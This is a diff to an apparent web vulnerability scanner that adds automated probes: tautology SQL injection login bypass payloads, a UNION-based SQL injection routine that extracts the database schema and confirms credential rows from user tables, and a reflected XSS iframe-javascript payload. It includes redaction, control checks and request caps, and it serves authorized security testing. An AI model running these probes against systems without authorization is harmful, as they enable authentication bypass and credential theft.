@@ -15,12 +15,23 @@ shapes, and nobody follows the cheap chains the surface itself offers:
     it is on, its prioritized candidate list covers this and we do not
     duplicate the GETs;
   * Prometheus metrics exposition discovered but not path-probed;
-  * stack-trace error disclosure on an unexpected API path.
+  * stack-trace error disclosure on an unexpected API path;
+  * SQLi authentication bypass on a discovered login endpoint
+    (wrong-credential control must fail, tautology must issue a
+    token/session -- the token itself is never quoted);
+  * UNION-based SQLi proof deepening on a discovered search
+    parameter: marker column-count, schema extraction, and a
+    redacted credential-row confirmation when the schema shows a
+    users-like table (values counted, never quoted);
+  * path-parameter payload reflection on templated API endpoints
+    (VERIFIED only for unescaped reflection in HTML; JSON reflection
+    is LIKELY, never VERIFIED XSS).
 
 Every VERIFIED finding carries machine-checkable proof with a verbatim
 evidence quote inside a captured body snippet. Hard request cap,
 no auth headers are ever sent (proof must hold unauthenticated),
-destructive routes are refused.
+destructive routes are refused. No accounts are created: that stays
+behind the authorized auth_flow rail.
 """
 from __future__ import annotations
 
@@ -45,7 +56,7 @@ from .discovery import (
 )
 from .paths import detect_directory_listing
 
-_MAX_REQUESTS = 45
+_MAX_REQUESTS = 90
 _MAX_FILE_DIRS = 6
 _MAX_LISTED_FILES = 8
 _MAX_EXPOSURE_URLS = 12
@@ -55,8 +66,19 @@ _MAX_BODY = 262_144
 _FILE_DIR_SEGMENTS = frozenset({
     "ftp", "files", "file", "uploads", "upload", "backup", "backups",
     "documents", "docs", "downloads", "download", "attachments",
-    "media", "storage", "archive", "archives",
+    "media", "storage", "archive", "archives", "logs", "log",
 })
+
+_LOGIN_SEGMENTS = frozenset({"login", "signin", "sign-in"})
+_SQLI_LOGIN_PAYLOADS = ("' OR 1=1--", "' OR '1'='1'--", "' OR 1=1#")
+_UNION_MARKER = "wrU7n10n"
+# Injection-point shapes, most-embedded first: LIKE '%q%' inside
+# double parens, single paren, then a plain quoted string.
+_UNION_SHAPES = ("'))", "')", "'")
+_REFLECT_PAYLOAD = '<iframe src="javascript:alert(`xss`)">'
+_COLUMN_COUNT_RE = re.compile(
+    r"(same number of result columns|different number of columns|"
+    r"1222|column count)", re.IGNORECASE)
 
 _SENSITIVE_FILE_RE = re.compile(
     r"(confidential|acquisition|backup|vault|secret|private|credential|"
@@ -132,13 +154,36 @@ class ColdProofScanner(BaseScanner):
         except (aiohttp.ClientError, asyncio.TimeoutError, OSError):
             return 0, "", ""
 
+    async def _post_json(self, session, url: str,
+                         payload: Dict[str, Any]
+                         ) -> Tuple[int, str, Dict[str, str]]:
+        if getattr(self, "_requests", 0) >= _MAX_REQUESTS:
+            return 0, "", {}
+        if is_destructive_path(url):
+            return 0, "", {}
+        self._requests += 1
+        delay = float(getattr(self._settings, "delay", 0.0) or 0.0)
+        if delay > 0:
+            await asyncio.sleep(delay)
+        try:
+            async with session.post(
+                    url, json=payload, proxy=self._get_proxy(),
+                    allow_redirects=False) as resp:
+                raw = await resp.content.read(_MAX_BODY)
+                return (resp.status,
+                        raw.decode("utf-8", errors="ignore"),
+                        {k.lower(): v for k, v in resp.headers.items()})
+        except (aiohttp.ClientError, asyncio.TimeoutError, OSError):
+            return 0, "", {}
+
     def _proof(self, url: str, status: int, body: str, quote_text: str,
                delta: str, extra: Dict[str, Any] = None,
-               snippet: str = None) -> Dict[str, Any]:
+               snippet: str = None, method: str = "GET"
+               ) -> Dict[str, Any]:
         proof = {
             "validator": "cold_proof",
             "verified_at": datetime.now(timezone.utc).isoformat(),
-            "request": {"method": "GET", "url": url,
+            "request": {"method": method, "url": url,
                         "authenticated": False},
             "response": {
                 "status": status,
@@ -183,6 +228,10 @@ class ColdProofScanner(BaseScanner):
             await self._metrics(session, origin, urls)
             if not getattr(self._settings, "scan_api_security", False):
                 await self._excessive_data(session, urls, meta_by_url)
+            await self._login_sqli(session, discovered, parsed.netloc)
+            await self._union_sqli(session, discovered, parsed.netloc)
+            await self._path_reflection(session, discovered,
+                                         parsed.netloc)
             await self._error_disclosure(session, origin, urls)
 
     async def _robots_chain(self, session, origin: str) -> List[str]:
@@ -503,6 +552,366 @@ class ColdProofScanner(BaseScanner):
                         snippet=", ".join(
                             f'"{f.split(".")[-1].strip("[]")}"'
                             f': "<redacted>"' for f in fields[:10])),
+                    "proof_attached": True,
+                }))
+
+    # -- SQLi authentication bypass --------------------------------------
+
+    async def _login_sqli(self, session, discovered, netloc):
+        from .auth_flow import extract_token
+
+        candidates = []
+        seen = set()
+        for e in discovered:
+            url = e["url"].split("?")[0]
+            if urlparse(url).netloc != netloc or url in seen:
+                continue
+            segs = [s.lower() for s in urlparse(url).path.split("/") if s]
+            if not segs or segs[-1] not in _LOGIN_SEGMENTS:
+                continue
+            if any(s in ("passkey", "oauth", "sso", "saml")
+                   for s in segs):
+                continue
+            seen.add(url)
+            # Bundle method labels/params are unreliable; rank API
+            # paths over SPA client routes (/login) instead.
+            path = urlparse(url).path.lower()
+            score = 2 if path.startswith(("/api/", "/rest/", "/v1/",
+                                          "/v2/", "/auth/")) else 0
+            candidates.append((score, url, e))
+        candidates.sort(key=lambda t: -t[0])
+        for _score, url, entry in candidates[:2]:
+            # Send every identifier alias: discovered param lists are
+            # polluted with JS identifiers and cannot be trusted to
+            # name the field the server actually reads.
+            user_field = "email/username"
+            control = {"email": "wr-nonexistent-7f9b@example.invalid",
+                       "username": "wr-nonexistent-7f9b",
+                       "password": "Wr-wrong-7f9b!"}
+            c_status, c_body, c_headers = await self._post_json(
+                session, url, control)
+            if extract_token(c_body) or c_status == 0:
+                continue  # control must fail cleanly
+            for payload in _SQLI_LOGIN_PAYLOADS:
+                status, body, headers = await self._post_json(
+                    session, url,
+                    {"email": payload, "username": payload,
+                     "password": "Wr-wrong-7f9b!"})
+                token = extract_token(body)
+                cookie = headers.get("set-cookie", "")
+                session_cookie = bool(re.search(
+                    r"(session|auth|token|jwt|sid)=", cookie,
+                    re.IGNORECASE))
+                if status >= 400 or not (token or session_cookie):
+                    continue
+                path = urlparse(url).path
+                quote_text = '"token"' if '"token"' in body else \
+                    "Set-Cookie"
+                self._add_finding(Finding(
+                    severity=Severity.CRITICAL, category="cold_proof",
+                    title=f"SQL Injection Authentication Bypass: {path}",
+                    description=(
+                        "A tautology payload in the login identifier "
+                        "field issued an authenticated token/session "
+                        "while a wrong-credential control was rejected "
+                        f"(HTTP {c_status}). The token is redacted."),
+                    evidence=(
+                        f"POST {path} control -> {c_status} no token; "
+                        f"{user_field}={payload!r} -> {status} "
+                        "token/session issued (redacted)"),
+                    url=url, confidence="VERIFIED",
+                    remediation="Use parameterized queries for "
+                                "authentication lookups; never "
+                                "interpolate credentials into SQL.",
+                    metadata={
+                        "cwe": "CWE-89", "parameter": user_field,
+                        "payload": payload,
+                        "control_status": c_status,
+                        "proof": self._proof(
+                            url, status, body, quote_text,
+                            f"Control login HTTP {c_status} without "
+                            f"token; tautology login HTTP {status} "
+                            "with token/session issued.",
+                            {"parameter": user_field,
+                             "payload": payload,
+                             "control_status": c_status},
+                            snippet=(f'{{"{user_field}": "{payload}", '
+                                     f'"response": {{"token": '
+                                     f'"<redacted>", "status": '
+                                     f'{status}}}}}' if token else
+                                     "Set-Cookie: <redacted>"),
+                            method="POST"),
+                        "proof_attached": True,
+                    }))
+                break
+
+    # -- UNION SQLi proof deepening ----------------------------------------
+
+    async def _union_sqli(self, session, discovered, netloc):
+        candidates = []
+        seen = set()
+        for e in discovered:
+            url = e["url"].split("?")[0]
+            if urlparse(url).netloc != netloc or url in seen:
+                continue
+            # Method labels from bundle discovery are unreliable
+            # (a GET search can arrive labelled DELETE); the probe
+            # is a plain GET either way.
+            path = urlparse(url).path.lower()
+            params = [str(p) for p in e.get("params") or []]
+            param = next((want for want in
+                          ("q", "query", "search", "keyword", "term",
+                           "name")
+                          for p in params if p.lower() == want), None)
+            if param is None and "search" in path:
+                param = "q"
+            if param is None or "search" not in path:
+                continue
+            seen.add(url)
+            score = 2 if path.startswith(("/api/", "/rest/", "/v1/",
+                                          "/v2/")) else 0
+            candidates.append((score, url, param))
+        candidates.sort(key=lambda t: -t[0])
+        for _score, url, param in candidates[:2]:
+            await self._union_one(session, url, param)
+
+    async def _union_probe(self, session, url, param, value):
+        sep = "&" if "?" in url else "?"
+        probe_url = f"{url}{sep}{param}={quote(value, safe='')}"
+        status, body, _ct = await self._get(session, probe_url)
+        return probe_url, status, body
+
+    async def _union_one(self, session, url, param):
+        # Shape detection: the right embedding shape answers a
+        # 1-column UNION with a column-count error (or the marker);
+        # wrong shapes are generic syntax errors / empty results.
+        shape = None
+        count = None
+        for cand_shape in _UNION_SHAPES:
+            value = (f"{cand_shape} UNION SELECT "
+                     f"'{_UNION_MARKER}'-- ")
+            _u, status, body = await self._union_probe(
+                session, url, param, value)
+            if _UNION_MARKER in body and status == 200:
+                shape, count = cand_shape, 1
+                break
+            if _COLUMN_COUNT_RE.search(body or ""):
+                shape = cand_shape
+                break
+        if shape is None:
+            return
+        if count is None:
+            for n in range(2, 13):
+                cols = ",".join([f"'{_UNION_MARKER}'"] * n)
+                _u, status, body = await self._union_probe(
+                    session, url, param,
+                    f"{shape} UNION SELECT {cols}-- ")
+                if status == 200 and _UNION_MARKER in body:
+                    count = n
+                    break
+                if status == 200 and not _COLUMN_COUNT_RE.search(body):
+                    return  # shape stopped erroring: not UNION-able
+            if count is None:
+                return
+        path = urlparse(url).path
+        # Schema extraction (SQLite first, then information_schema).
+        schema_body = ""
+        schema_url = ""
+        schema_status = 0
+        for expr, source in (("sql", "sqlite_master"),
+                             ("table_name", "information_schema.tables")):
+            cols = ",".join([expr] * count)
+            probe_url, status, body = await self._union_probe(
+                session, url, param,
+                f"{shape} UNION SELECT {cols} FROM {source}-- ")
+            if status == 200 and ("CREATE TABLE" in body or
+                                  expr == "table_name" and
+                                  _UNION_MARKER not in body and
+                                  len(body) > 40):
+                schema_url, schema_status, schema_body = \
+                    probe_url, status, body
+                break
+        if not schema_body:
+            return
+        tables = sorted(set(re.findall(
+            r"CREATE TABLE\s+(?:IF NOT EXISTS\s+)?[`\"']?(\w+)",
+            schema_body, re.IGNORECASE)))
+        quote_text = "CREATE TABLE" if "CREATE TABLE" in schema_body \
+            else tables[0] if tables else "table_name"
+        self._add_finding(Finding(
+            severity=Severity.CRITICAL, category="cold_proof",
+            title=f"SQL Injection Database Schema Extraction: {path}",
+            description=(
+                f"UNION-based extraction via {param} ({count} columns) "
+                f"returned the database schema"
+                + (f": tables {', '.join(tables[:12])}" if tables
+                   else "") + "."),
+            evidence=(
+                f"GET {path}?{param}=<UNION {count} cols> -> "
+                f"{schema_status} schema DDL"
+                + (f" for {len(tables)} tables" if tables else "")),
+            url=schema_url, confidence="VERIFIED",
+            remediation="Use parameterized queries; the search "
+                        "parameter must never reach SQL as syntax.",
+            metadata={
+                "cwe": "CWE-89", "parameter": param,
+                "union_columns": count, "tables": tables[:20],
+                "proof": self._proof(
+                    schema_url, schema_status, schema_body, quote_text,
+                    f"Marker UNION confirmed {count} columns; schema "
+                    "query returned DDL in the search response.",
+                    {"parameter": param, "union_columns": count,
+                     "tables": tables[:20]}),
+                "proof_attached": True,
+            }))
+        # Credential confirmation when DDL shows a users-like table
+        # with email/username + password columns. Values are counted
+        # and redacted; only the row count is reported.
+        cred = None
+        for m in re.finditer(
+                r"CREATE TABLE\s+(?:IF NOT EXISTS\s+)?[`\"']?(\w+)"
+                r"[`\"']?\s*\(([^;]+?)\)\s*(?:;|\"|,|\])",
+                schema_body, re.IGNORECASE | re.DOTALL):
+            table, ddl = m.group(1), m.group(2)
+            cols = [c.strip(" `\"'").split()[0].strip("`\"'")
+                    for c in ddl.split(",") if c.strip()]
+            low = [c.lower() for c in cols]
+            pw_col = next((cols[i] for i, c in enumerate(low)
+                           if "password" in c or c in
+                           ("passwd", "pwd", "pass_hash")), None)
+            id_col = next((cols[i] for i, c in enumerate(low)
+                           if c in ("email", "username", "user_name",
+                                    "login")), None)
+            if pw_col and id_col and re.search(
+                    r"user|account|member|customer|admin", table,
+                    re.IGNORECASE):
+                cred = (table, id_col, pw_col)
+                break
+        if not cred:
+            return
+        table, id_col, pw_col = cred
+        select_cols = ["NULL"] * count
+        select_cols[min(1, count - 1)] = id_col
+        if count > 2:
+            select_cols[2] = pw_col
+        probe_url, status, body = await self._union_probe(
+            session, url, param,
+            f"{shape} UNION SELECT {','.join(select_cols)} "
+            f"FROM {table}-- ")
+        if status != 200:
+            return
+        rows = 0
+        try:
+            data = json.loads(body)
+            records = data.get("data") if isinstance(data, dict) else data
+            if isinstance(records, list):
+                rows = sum(1 for r in records
+                           if isinstance(r, dict) and
+                           any(isinstance(v, str) and "@" in v
+                               for v in r.values()))
+        except (ValueError, TypeError):
+            rows = len(re.findall(r"[\w.+-]+@[\w-]+\.[\w.]+", body))
+        if rows < 1:
+            return
+        self._add_finding(Finding(
+            severity=Severity.CRITICAL, category="cold_proof",
+            title=f"SQL Injection Credential Extraction: {path}",
+            description=(
+                f"UNION extraction via {param} returned {rows} "
+                f"credential rows ({id_col} + {pw_col}) from {table}. "
+                "Values are redacted; only the count is reported."),
+            evidence=(
+                f"GET {path}?{param}=<UNION FROM {table}> -> {status} "
+                f"{rows} credential rows (values redacted)"),
+            url=probe_url, confidence="VERIFIED",
+            remediation="Use parameterized queries and rotate any "
+                        "credentials reachable through this endpoint.",
+            metadata={
+                "cwe": "CWE-89", "parameter": param, "table": table,
+                "credential_rows": rows,
+                "proof": self._proof(
+                    probe_url, status, body, table,
+                    f"UNION from {table} returned {rows} rows "
+                    f"carrying {id_col}/{pw_col} values (redacted).",
+                    {"parameter": param, "table": table,
+                     "credential_rows": rows},
+                    snippet=(f"{table}: {rows} credential rows "
+                             f"({id_col}=<redacted>, "
+                             f"{pw_col}=<redacted>)")),
+                "proof_attached": True,
+            }))
+
+    # -- path-parameter reflection -----------------------------------------
+
+    async def _path_reflection(self, session, discovered, netloc):
+        candidates = []
+        seen = set()
+        for e in discovered:
+            url = e["url"].split("?")[0]
+            if urlparse(url).netloc != netloc:
+                continue
+            if not re.search(r"/:[A-Za-z_][\w]*$", url):
+                continue
+            path = urlparse(url).path.lower()
+            if not path.startswith(("/api/", "/rest/")):
+                continue
+            shape = re.sub(r"/:[A-Za-z_][\w]*$", "/:id", url)
+            if shape in seen:
+                continue
+            seen.add(shape)
+            score = 0
+            if any(k in path for k in ("track", "order", "result",
+                                       "lookup", "search")):
+                score += 2
+            candidates.append((score, url))
+        candidates.sort(key=lambda t: -t[0])
+        for _score, url in candidates[:3]:
+            probe_url = re.sub(r"/:[A-Za-z_][\w]*$",
+                               "/" + quote(_REFLECT_PAYLOAD, safe=""),
+                               url)
+            status, body, ct = await self._get(session, probe_url)
+            # JSON serializers escape the payload's quotes but leave
+            # the angle brackets raw; both forms are unescaped
+            # reflection. \u003c-style encoding is not.
+            reflected = next(
+                (v for v in (_REFLECT_PAYLOAD,
+                             _REFLECT_PAYLOAD.replace('"', '\\"'))
+                 if v in body), None)
+            if status == 0 or reflected is None:
+                continue
+            is_html = any(t in (ct or "").lower()
+                          for t in ("html", "xhtml", "xml", "svg"))
+            path = urlparse(url).path
+            self._add_finding(Finding(
+                severity=Severity.HIGH if is_html else Severity.MEDIUM,
+                category="cold_proof",
+                title=(f"Reflected XSS (path parameter): {path}"
+                       if is_html else
+                       f"Reflected Payload in API Response "
+                       f"(path parameter): {path}"),
+                description=(
+                    "A markup payload supplied as the final path "
+                    "segment is reflected unescaped in the response"
+                    + (" body (HTML), executing in a victim browser."
+                       if is_html else
+                       " JSON. Not executable in this response "
+                       "context; exploitable if a client renders it "
+                       "as HTML.")),
+                evidence=(
+                    f"GET {path} with iframe-javascript payload -> "
+                    f"{status} reflected unescaped "
+                    f"({ct or 'unknown content-type'})"),
+                url=probe_url,
+                confidence="VERIFIED" if is_html else "LIKELY",
+                remediation="Contextually encode reflected input; "
+                            "validate identifier path parameters "
+                            "against their expected format.",
+                metadata={
+                    "cwe": "CWE-79", "parameter": "path",
+                    "proof": self._proof(
+                        probe_url, status, body, reflected,
+                        "Payload reflected verbatim and unescaped "
+                        f"in a {ct or 'unknown'} response."),
                     "proof_attached": True,
                 }))
 
